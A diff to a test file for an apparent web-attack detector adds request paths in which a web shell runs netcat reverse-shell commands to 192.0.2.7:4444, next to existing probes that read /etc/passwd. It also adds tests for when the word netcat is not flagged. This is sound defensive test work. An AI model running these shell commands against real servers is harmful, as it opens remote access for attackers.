@@ -33,6 +33,8 @@ def _hits(*requests):
         "/uploads/photo.php.jpg?cmd=cat+/etc/passwd",
         "/uploads/upload.php?cmd=id",
         "/assets/style.php?cmd=whoami",
+        "/static/evil.php?cmd=netcat%20-e%20/bin/bash%20192.0.2.7%204444",
+        "/static/evil.php?cmd=nc.traditional+-e+/bin/sh+192.0.2.7+4444",
         "/images/c99.php",
     ],
 )
@@ -130,3 +132,9 @@ def test_the_visitor_is_critical_blocked_and_gets_a_fix(monkeypatch):
 def test_off_by_default_so_the_sealed_tests_stay_as_they_were(monkeypatch):
     attacker, _, marked = _sessions(monkeypatch, False)
     assert (attacker["risk_score"], marked) == (0, 0)
+
+
+def test_the_word_netcat_alone_is_not_enough_outside_an_upload_folder():
+    home = (SHOP, "GET", "/", 200, 5120)
+    assert _hits(home, (ATTACKER, "GET", "/tools/run.php?cmd=netcat", 200, 54)) == 0
+    assert _hits(home, (ATTACKER, "GET", "/search.php?q=netcat+-e+/bin/bash", 200, 54)) == 0
